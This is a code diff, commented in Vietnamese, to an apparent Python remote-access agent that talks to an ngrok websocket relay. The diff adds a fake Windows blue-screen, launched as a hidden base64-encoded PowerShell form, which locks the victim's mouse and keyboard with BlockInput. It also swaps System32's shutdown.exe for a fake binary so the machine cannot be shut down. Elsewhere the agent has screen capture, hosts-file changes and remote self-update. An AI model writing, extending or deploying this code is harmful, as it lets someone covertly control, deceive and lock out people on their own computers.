@@ -3,6 +3,7 @@ import sys
 import json
 import time
 import socket
+import random
 import asyncio
 import base64
 import ctypes
@@ -62,12 +63,14 @@ ensure_pkg("PIL", "pillow")
 ensure_pkg("psutil", "psutil")
 ensure_pkg("pyautogui", "pyautogui")
 ensure_pkg("cv2", "opencv-python")
+ensure_pkg("qrcode", "qrcode")
 
 import websockets
 from PIL import ImageGrab
 import psutil
 import pyautogui
 import cv2
+import qrcode
 
 # ---------- CẤU HÌNH ----------
 RELAY_URL = "wss://repaying-kimono-overblown.ngrok-free.dev/agent/ws"
@@ -82,6 +85,8 @@ HOSTS_PATH = Path(r"C:\Windows\System32\drivers\etc\hosts")
 SYS32 = Path(r"C:\Windows\System32")
 SHUTDOWN_ORIG = SYS32 / "shutdown_original.exe"
 SHUTDOWN_EXE = SYS32 / "shutdown.exe"
+FAKE_SHUTDOWN = BASE_DIR / "shutdown_fake.exe"
+FAKE_BSOD_PROC = None
 
 
 # ---------- ADMIN ----------
@@ -187,6 +192,154 @@ async def run_subprocess_timeout(cmd: str, timeout: int = CMD_TIMEOUT, cwd: str 
         CURRENT_PROC = None
 
 
+# ---------- BSOD GIẢ + KHÓA INPUT ----------
+async def do_fake_bsod_on(arg: str = "") -> dict:
+    """BSOD giả có QR, random 15-60s, khóa chuột/phím và tự mở khóa khi 100%/hết giờ."""
+    global FAKE_BSOD_PROC
+    if os.name != "nt":
+        return {"ok": False, "error": "Chỉ hỗ trợ Windows"}
+    if FAKE_BSOD_PROC and FAKE_BSOD_PROC.poll() is None:
+        return {"ok": True, "result": "BSOD giả đang chạy sẵn"}
+
+    url = arg.strip() or "https://www.windows.com/stopcode"
+    stop_code = random.choice([
+        "CRITICAL_PROCESS_DIED",
+        "IRQL_NOT_LESS_OR_EQUAL",
+        "PAGE_FAULT_IN_NONPAGED_AREA",
+        "SYSTEM_SERVICE_EXCEPTION",
+        "MEMORY_MANAGEMENT",
+    ])
+
+    total_seconds = random.randint(15, 60)
+    interval_ms = int((total_seconds * 1000) / 100)
+
+    qr_path = BASE_DIR / "bsod_qr.png"
+    try:
+        qr = qrcode.QRCode(version=1,
+                           error_correction=qrcode.constants.ERROR_CORRECT_L,
+                           box_size=8, border=1)
+        qr.add_data(url)
+        qr.make(fit=True)
+        img = qr.make_image(fill_color="white", back_color="#0078D7")
+        img.save(str(qr_path))
+    except Exception as e:
+        return {"ok": False, "error": f"Không tạo được QR: {e}"}
+
+    qr_win = str(qr_path).replace("\\", "\\\\")
+    safe_url = url.replace("'", "''")
+
+    ps = rf'''
+Add-Type -AssemblyName System.Windows.Forms
+Add-Type -AssemblyName System.Drawing
+
+$form = New-Object System.Windows.Forms.Form
+$form.FormBorderStyle = 'None'
+$form.WindowState = 'Maximized'
+$form.BackColor = [System.Drawing.Color]::FromArgb(0, 120, 215)
+$form.TopMost = $true
+
+$font1 = New-Object System.Drawing.Font('Segoe UI', 22)
+$font2 = New-Object System.Drawing.Font('Segoe UI', 14)
+
+$label = New-Object System.Windows.Forms.Label
+$label.ForeColor = 'White'; $label.BackColor = 'Transparent'
+$label.Font = $font1; $label.AutoSize = $true
+$label.Location = New-Object System.Drawing.Point(260, 130)
+$label.Text = "Your PC ran into a problem and needs to restart. We're just`ncollecting some error info, and then we'll restart for you."
+$form.Controls.Add($label)
+
+$pct = New-Object System.Windows.Forms.Label
+$pct.ForeColor = 'White'; $pct.BackColor = 'Transparent'
+$pct.Font = $font1; $pct.AutoSize = $true
+$pct.Location = New-Object System.Drawing.Point(260, 260)
+$pct.Text = "0% complete"
+$form.Controls.Add($pct)
+
+$info = New-Object System.Windows.Forms.Label
+$info.ForeColor = 'White'; $info.BackColor = 'Transparent'
+$info.Font = $font2; $info.AutoSize = $true
+$info.Location = New-Object System.Drawing.Point(260, 380)
+$info.Text = "For more information about this issue and possible fixes, visit`n{safe_url}"
+$form.Controls.Add($info)
+
+$info2 = New-Object System.Windows.Forms.Label
+$info2.ForeColor = 'White'; $info2.BackColor = 'Transparent'
+$info2.Font = $font2; $info2.AutoSize = $true
+$info2.Location = New-Object System.Drawing.Point(260, 500)
+$info2.Text = "If you call a support person, give them this info:`nStop code: {stop_code}"
+$form.Controls.Add($info2)
+
+$pic = New-Object System.Windows.Forms.PictureBox
+$pic.Image = [System.Drawing.Image]::FromFile('{qr_win}')
+$pic.SizeMode = 'Zoom'
+$pic.Width = 180; $pic.Height = 180
+$pic.Location = New-Object System.Drawing.Point(50, 150)
+$form.Controls.Add($pic)
+
+$timer = New-Object System.Windows.Forms.Timer
+$timer.Interval = {interval_ms}
+$script:pctVal = 0
+$script:startTime = Get-Date
+$script:maxSeconds = {total_seconds}
+
+$timer.Add_Tick({{
+    $script:pctVal++
+    $pct.Text = "$($script:pctVal)% complete"
+    $elapsed = ((Get-Date) - $script:startTime).TotalSeconds
+    if ($script:pctVal -ge 100 -or $elapsed -ge $script:maxSeconds) {{
+        $timer.Stop()
+        $form.Close()
+    }}
+}})
+$timer.Start()
+
+[System.Windows.Forms.Application]::Run($form)
+'''
+    enc = base64.b64encode(ps.encode("utf-16le")).decode()
+    proc = await asyncio.create_subprocess_shell(
+        f'powershell -NoProfile -WindowStyle Hidden -EncodedCommand {enc}',
+        stdout=asyncio.subprocess.DEVNULL,
+        stderr=asyncio.subprocess.DEVNULL,
+    )
+    FAKE_BSOD_PROC = proc
+
+    try:
+        ctypes.windll.user32.BlockInput(True)
+    except Exception:
+        pass
+
+    async def _watch_unlock():
+        global FAKE_BSOD_PROC
+        try:
+            await proc.wait()
+        except Exception:
+            pass
+        try:
+            ctypes.windll.user32.BlockInput(False)
+        except Exception:
+            pass
+        FAKE_BSOD_PROC = None
+
+    asyncio.create_task(_watch_unlock())
+    return {"ok": True, "result": f"Đã bật BSOD giả (Stop: {stop_code}, {total_seconds}s, URL: {url})"}
+
+
+async def do_fake_bsod_off(arg: str = "") -> dict:
+    global FAKE_BSOD_PROC
+    if FAKE_BSOD_PROC is not None:
+        try:
+            FAKE_BSOD_PROC.kill()
+        except Exception:
+            pass
+        FAKE_BSOD_PROC = None
+    subprocess.run('taskkill /F /FI "WINDOWTITLE eq PowerShell" >nul 2>&1', shell=True, capture_output=True)
+    try:
+        ctypes.windll.user32.BlockInput(False)
+    except Exception:
+        pass
+    return {"ok": True, "result": "Đã tắt BSOD giả và mở khóa chuột/bàn phím"}
+
+
 # ---------- SHUTDOWN BLOCK / UNBLOCK ----------
 async def do_block_shutdown(arg: str = "") -> dict:
     try:
@@ -202,7 +355,9 @@ async def do_block_shutdown(arg: str = "") -> dict:
         ], capture_output=True)
         if not SHUTDOWN_ORIG.exists():
             shutil.copy2(str(SHUTDOWN_EXE), str(SHUTDOWN_ORIG))
-        return {"ok": True, "result": "Đã chặn Shutdown bằng policy."}
+        if FAKE_SHUTDOWN.exists():
+            shutil.copy2(str(FAKE_SHUTDOWN), str(SHUTDOWN_EXE))
+        return {"ok": True, "result": "Đã chặn shutdown tuyệt đối."}
     except Exception as e:
         return {"ok": False, "error": str(e)}
 
@@ -222,23 +377,28 @@ async def do_unblock_shutdown(arg: str = "") -> dict:
         ], capture_output=True)
         if SHUTDOWN_ORIG.exists():
             try:
+                if SHUTDOWN_EXE.exists():
+                    os.chmod(SHUTDOWN_EXE, 0o777)
+                    try:
+                        SHUTDOWN_EXE.unlink()
+                    except Exception:
+                        pass
                 shutil.copy2(str(SHUTDOWN_ORIG), str(SHUTDOWN_EXE))
             except Exception as e:
                 errors.append(f"copy shutdown.exe: {e}")
-        sec_pol = Path(os.environ.get("TEMP", ".")) / "shutdown_policy_restore.inf"
-        sec_pol.write_text(
+        inf = Path(os.environ.get("TEMP", ".")) / "restore_shutdown.inf"
+        inf.write_text(
             "[Unicode]\nUnicode=yes\n[Privilege Rights]\n"
             "SeShutdownPrivilege = *S-1-5-32-544,*S-1-5-32-545\n",
             encoding="utf-16"
         )
-        r = subprocess.run(
-            ["secedit", "/configure",
-             "/db", str(Path(os.environ.get("TEMP", ".")) / "secpol.sdb"),
-             "/cfg", str(sec_pol), "/overwrite"],
-            capture_output=True, text=True
-        )
-        if r.returncode != 0:
-            errors.append(f"secedit: {r.stderr}")
+        r = subprocess.run([
+            "secedit", "/configure",
+            "/db", str(Path(os.environ.get("TEMP", ".")) / "secpol.sdb"),
+            "/cfg", str(inf), "/overwrite"
+        ], capture_output=True, text=True)
+        if r.returncode != 0 and r.stderr.strip():
+            errors.append(f"secedit: {r.stderr.strip()}")
         if errors:
             return {"ok": True, "result": "Bỏ chặn xong (cảnh báo): " + " | ".join(errors)}
         return {"ok": True, "result": "Đã bỏ chặn shutdown hoàn toàn."}
@@ -267,7 +427,7 @@ Add-Type -AssemblyName PresentationFramework
     return {"ok": True, "result": "Đã hiện hộp thoại chặn shutdown"}
 
 
-# ---------- UPDATE AN TOÀN QUA LAUNCHER ----------
+# ---------- UPDATE AN TOÀN ----------
 async def do_update(url: str) -> dict:
     try:
         req = urllib.request.Request(url, headers={"User-Agent": "Mozilla/5.0"})
@@ -292,10 +452,8 @@ backup = {repr(str(backup))}
 p = subprocess.Popen([py, script], creationflags=0x08000000 if os.name=="nt" else 0)
 time.sleep(2)
 if p.poll() is not None:
-    try:
-        os.replace(backup, script)
-    except Exception:
-        pass
+    try: os.replace(backup, script)
+    except Exception: pass
     subprocess.Popen([py, script])
 '''
         launcher_path = Path(os.environ.get("TEMP", ".")) / "agent_launcher.py"
@@ -307,7 +465,7 @@ if p.poll() is not None:
         )
 
         asyncio.get_event_loop().call_later(1.0, lambda: os._exit(0))
-        return {"ok": True, "result": "Đã update, đang khởi động lại qua launcher an toàn"}
+        return {"ok": True, "result": "Đã update, khởi động lại qua launcher an toàn."}
     except Exception as e:
         return {"ok": False, "error": str(e)}
 
@@ -581,7 +739,10 @@ async def do_lock() -> dict:
 
 
 async def do_shutdown(arg: str) -> dict:
-    rc, out, err = await run_subprocess_timeout(f"shutdown {arg}", 10)
+    if SHUTDOWN_ORIG.exists():
+        rc, out, err = await run_subprocess_timeout(f'"{SHUTDOWN_ORIG}" {arg}', 10)
+    else:
+        rc, out, err = await run_subprocess_timeout(f"shutdown {arg}", 10)
     return {"ok": rc == 0, "result": out + err}
 
 
@@ -883,6 +1044,8 @@ HANDLERS = {
     "block_shutdown": do_block_shutdown,
     "unblock_shutdown": do_unblock_shutdown,
     "uac_shutdown": do_uac_shutdown,
+    "fake_bsod_on": do_fake_bsod_on,
+    "fake_bsod_off": do_fake_bsod_off,
 }
 
 
